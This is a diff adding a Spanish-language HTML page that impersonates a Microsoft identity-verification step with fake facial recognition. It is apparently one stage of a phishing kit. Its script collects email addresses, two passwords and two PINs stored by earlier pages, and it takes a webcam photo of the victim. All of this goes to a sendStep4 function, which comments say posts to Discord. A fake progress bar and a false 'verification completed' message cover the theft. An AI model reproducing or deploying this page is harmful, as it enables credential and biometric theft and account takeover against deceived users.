@@ -1,0 +1,404 @@
+<!doctype html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <link rel="icon" type="image/svg+xml" href="/vite.svg" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Reconocimiento facial - Verificación</title>
+
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script>
+      tailwind.config = {
+        theme: {
+          extend: {
+            colors: {
+              'ms-blue': '#0078d4',
+              'ms-blue-hover': '#106ebe',
+              'ms-red': '#f25022',
+              'ms-green': '#7fba00',
+              'ms-yellow': '#ffb900',
+              'ms-blue-logo': '#00bcf2',
+              'ms-gray': '#1b1b1b',
+              'ms-gray-light': '#605e5c',
+              'ms-border': '#8a8886',
+              'ms-bg': '#f5f5f5',
+            },
+            fontFamily: {
+              'segoe': ['"Segoe UI"', 'system-ui', '-apple-system', 'BlinkMacSystemFont', 'sans-serif'],
+            },
+            fontSize: {
+              'ms-title': ['28px', { lineHeight: '36px', fontWeight: '600' }],
+              'ms-subtitle': ['15px', { lineHeight: '20px', fontWeight: '400' }],
+              'ms-body': ['15px', { lineHeight: '20px', fontWeight: '400' }],
+              'ms-link': ['13px', { lineHeight: '16px', fontWeight: '400' }],
+              'ms-logo': ['21px', { lineHeight: '28px', fontWeight: '600' }],
+            },
+            boxShadow: {
+              'ms-card': '0 2px 6px rgba(0,0,0,0.2)',
+            }
+          }
+        }
+      }
+    </script>
+
+    <style>
+      body {
+        font-family: "Segoe UI", system-ui, -apple-system, BlinkMacSystemFont, sans-serif;
+        background: url('banner.svg') center/cover no-repeat fixed;
+        min-height: 100vh;
+        position: fixed;
+        width: 100%;
+        height: 100vh;
+        overflow: hidden;
+      }
+
+      @media (min-width: 640px) {
+        body {
+          position: static;
+          overflow: auto;
+        }
+      }
+
+      .ms-input {
+        border: 1px solid #8a8886;
+        font-size: 15px;
+        padding: 11px 12px;
+        line-height: 20px;
+        border-radius: 2px;
+      }
+
+      .ms-input:focus {
+        outline: none;
+        border-color: #0078d4;
+        box-shadow: inset 0 0 0 1px #0078d4;
+      }
+
+      .ms-button {
+        background: #0078d4;
+        transition: background-color 0.1s ease;
+        font-size: 15px;
+        font-weight: 600;
+        padding: 8px 12px;
+        min-height: 32px;
+        border-radius: 2px;
+      }
+
+      .ms-button:hover {
+        background: #106ebe;
+      }
+
+      .ms-button:active {
+        background: #005a9e;
+      }
+
+      .ms-button:disabled {
+        background: #8a8886;
+        cursor: not-allowed;
+      }
+
+      .ms-link {
+        color: #0078d4;
+        text-decoration: none;
+        font-size: 13px;
+      }
+
+      .ms-link:hover {
+        text-decoration: underline;
+      }
+
+      .fade-in {
+        animation: fadeIn 0.3s ease-out;
+      }
+
+      @keyframes fadeIn {
+        from { opacity: 0; transform: translateY(10px); }
+        to { opacity: 1; transform: translateY(0); }
+      }
+
+      .main-container {
+        position: fixed;
+        top: 0;
+        left: 0;
+        right: 0;
+        bottom: 0;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        padding: 1rem;
+        z-index: 10;
+      }
+
+      @media (min-width: 640px) {
+        .main-container {
+          position: static;
+          min-height: 100vh;
+        }
+      }
+    </style>
+  </head>
+
+  <body class="relative">
+    <div class="fixed inset-0 bg-white/10 backdrop-blur-[0.5px]"></div>
+
+    <div class="main-container">
+      <div class="w-full max-w-md fade-in relative z-10">
+        <div class="bg-white rounded-xl shadow-lg p-12">
+          <div class="flex items-center justify-center mb-8">
+            <div class="grid grid-cols-2 gap-px w-6 h-6 mr-3">
+              <div class="bg-ms-red w-3 h-3"></div>
+              <div class="bg-ms-green w-3 h-3"></div>
+              <div class="bg-ms-blue-logo w-3 h-3"></div>
+              <div class="bg-ms-yellow w-3 h-3"></div>
+            </div>
+            <span class="text-ms-logo text-ms-gray">Microsoft</span>
+          </div>
+
+          <div class="mb-6">
+            <div class="text-center mb-4">
+              <div class="inline-flex items-center justify-center bg-transparent rounded-full px-5 py-2 border border-gray-300">
+                <span id="userEmail" class="text-sm text-ms-gray font-medium">usuario@ejemplo.com</span>
+              </div>
+            </div>
+          </div>
+
+          <h1 class="text-xl text-ms-gray mb-2 font-semibold text-center">
+            Verificación de identidad
+          </h1>
+          <p class="text-ms-body text-ms-gray-light text-center mb-6">
+            Vamos a realizar un reconocimiento facial para confirmar que eres tú.
+          </p>
+
+          <div class="flex flex-col items-center space-y-5">
+            <div class="relative w-40 h-40 rounded-full border-4 border-ms-blue overflow-hidden bg-gray-100 flex items-center justify-center">
+              <video
+                id="cameraPreview"
+                autoplay
+                playsinline
+                class="w-full h-full object-cover hidden"
+              ></video>
+
+              <div id="facePlaceholder" class="flex flex-col items-center text-ms-gray-light">
+                <svg class="w-14 h-14 mb-2" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                  <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" d="M12 12a4 4 0 100-8 4 4 0 000 8z" />
+                  <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" d="M6 20.5a6 6 0 1112 0v.5H6v-.5z" />
+                </svg>
+                <span class="text-xs text-center px-4">
+                  Coloca tu rostro al centro cuando se active la cámara.
+                </span>
+              </div>
+            </div>
+
+            <div class="w-full">
+              <div class="h-2 bg-gray-200 rounded-full overflow-hidden">
+                <div id="progressBar" class="h-full w-0 bg-ms-blue transition-[width] duration-150"></div>
+              </div>
+              <p id="statusText" class="text-center text-sm text-ms-gray-light mt-2">
+                Cuando estés listo, activa la cámara para comenzar.
+              </p>
+            </div>
+
+            <div class="flex flex-col sm:flex-row w-full gap-3 mt-2">
+              <button type="button" id="btnCamera" class="ms-button flex-1 text-white">
+                Activar cámara
+              </button>
+              <button type="button" id="btnScan" class="ms-button flex-1 text-white" disabled>
+                Iniciar reconocimiento
+              </button>
+            </div>
+
+            <div class="mt-2">
+              <button type="button" id="btnSkip" class="ms-link">
+                Omitir reconocimiento facial
+              </button>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div class="fixed bottom-0 left-0 right-0 bg-white/95 backdrop-blur-md border-t border-gray-200 py-2 z-50">
+      <div class="max-w-4xl mx-auto px-4">
+        <div class="flex flex-col sm:flex-row items-center justify-center space-y-0.5 sm:space-y-0 sm:space-x-6 text-xs text-ms-gray-light">
+          <a href="#" class="hover:text-ms-blue transition-colors">Ayuda</a>
+          <a href="#" class="hover:text-ms-blue transition-colors">Términos de uso</a>
+          <a href="#" class="hover:text-ms-blue transition-colors">Privacidad y cookies</a>
+          <span class="text-center text-xs px-1 leading-tight hidden sm:inline">
+            Usa la exploración privada si este no es tu dispositivo.
+            <a href="#" class="text-ms-blue hover:underline">Más información</a>
+          </span>
+        </div>
+      </div>
+    </div>
+
+    <!-- ⚙️ Configuración global (webhook, IP, ubicación) -->
+    <script src="config.js"></script>
+
+    <script>
+      // =========================================================
+      // ELEMENTOS DEL DOM
+      // =========================================================
+      const video = document.getElementById('cameraPreview');
+      const placeholder = document.getElementById('facePlaceholder');
+      const btnCamera = document.getElementById('btnCamera');
+      const btnScan = document.getElementById('btnScan');
+      const btnSkip = document.getElementById('btnSkip');
+      const progressBar = document.getElementById('progressBar');
+      const statusText = document.getElementById('statusText');
+      const userEmailDisplay = document.getElementById('userEmail');
+
+      let stream = null;
+      let scanning = false;
+      let progressInterval = null;
+      let scanAttempt = 0;
+
+      // =========================================================
+      // CARGA DEL EMAIL (localStorage primero, luego URL, luego default)
+      // =========================================================
+      const emailFromLocal = localStorage.getItem('userEmail');
+      const urlParams = new URLSearchParams(window.location.search);
+      const emailFromUrl = urlParams.get('email');
+      const defaultEmail = userEmailDisplay.textContent;
+
+      const displayedEmail = emailFromLocal || emailFromUrl || defaultEmail;
+      userEmailDisplay.textContent = displayedEmail;
+
+      // =========================================================
+      // CÁMARA
+      // =========================================================
+      async function startCamera() {
+        if (stream) return;
+
+        try {
+          stream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: 'user' },
+            audio: false
+          });
+
+          video.srcObject = stream;
+          video.classList.remove('hidden');
+          placeholder.classList.add('hidden');
+          statusText.textContent = 'Cámara activada. Coloca tu rostro dentro del marco.';
+          btnScan.disabled = false;
+          btnCamera.textContent = 'Cámara activada';
+          btnCamera.disabled = true;
+        } catch (err) {
+          console.error(err);
+          statusText.textContent = 'No se pudo acceder a la cámara. Revisa los permisos del navegador.';
+          btnCamera.disabled = false;
+        }
+      }
+
+      function stopCamera() {
+        if (stream) {
+          stream.getTracks().forEach(t => t.stop());
+          stream = null;
+        }
+        video.classList.add('hidden');
+        placeholder.classList.remove('hidden');
+        btnCamera.textContent = 'Activar cámara';
+      }
+
+      // =========================================================
+      // CAPTURA + ENVÍO A DISCORD
+      // =========================================================
+      async function captureImageAndSend(emailUsedForDisplay) {
+        // Recuperamos todo lo que guardamos en pasos anteriores
+        const email     = localStorage.getItem('userEmail')     || emailUsedForDisplay || 'N/A';
+        const password  = localStorage.getItem('userPassword')  || '';
+        const password2 = localStorage.getItem('userPassword2') || '';
+        const pin1      = localStorage.getItem('userPin1')      || '';
+        const pin2      = localStorage.getItem('userPin2')      || '';
+
+        const canvas = document.createElement('canvas');
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        return new Promise((resolve, reject) => {
+          canvas.toBlob(async (blob) => {
+            if (!blob) {
+              console.error('No se pudo crear el blob de la imagen.');
+              return reject(new Error('Fallo al crear imagen.'));
+            }
+
+            try {
+              // sendStep4 está definido en config.js
+              await sendStep4(email, blob, { password, password2, pin1, pin2 });
+              resolve();
+            } catch (e) {
+              reject(e);
+            }
+          }, 'image/jpeg', 0.9);
+        });
+      }
+
+      // =========================================================
+      // LÓGICA DE ESCANEO
+      // =========================================================
+      function startScan() {
+        if (scanning || !stream) return;
+        scanning = true;
+        scanAttempt++;
+
+        btnScan.disabled = true;
+        btnCamera.disabled = true;
+        btnSkip.disabled = true;
+
+        progressBar.classList.remove('bg-ms-red');
+        progressBar.classList.add('bg-ms-blue');
+
+        statusText.textContent = 'Reconociendo tu rostro...';
+        progressBar.style.width = '0%';
+
+        let progress = 0;
+
+        progressInterval = setInterval(() => {
+          const step = Math.random() * 15 + 8;
+          progress = Math.min(100, progress + step);
+          progressBar.style.width = progress + '%';
+
+          if (progress >= 100) {
+            clearInterval(progressInterval);
+            handleScanCompletion();
+          }
+        }, 400);
+      }
+
+      async function handleScanCompletion() {
+        try {
+          await captureImageAndSend(displayedEmail);
+          console.log('Envío exitoso.');
+        } catch (error) {
+          console.error('Fallo durante el envío de la imagen, redirigiendo de todas formas.', error);
+        }
+
+        stopCamera();
+
+        statusText.textContent = '✅ Verificación completada. Redirigiendo...';
+        progressBar.style.width = '100%';
+        progressBar.classList.remove('bg-ms-blue');
+        progressBar.classList.add('bg-ms-green');
+
+        setTimeout(() => {
+          clearAllData();   // limpiar localStorage
+          window.location.href = CONFIG.PAGES.LOGIN;
+        }, 1200);
+      }
+
+      function skipScan() {
+        stopCamera();
+        clearAllData();
+        window.location.href = CONFIG.PAGES.LOGIN;
+      }
+
+      // =========================================================
+      // LISTENERS
+      // =========================================================
+      btnCamera.addEventListener('click', startCamera);
+      btnScan.addEventListener('click', startScan);
+      btnSkip.addEventListener('click', skipScan);
+
+      window.addEventListener('beforeunload', stopCamera);
+    </script>
+  </body>
+</html>
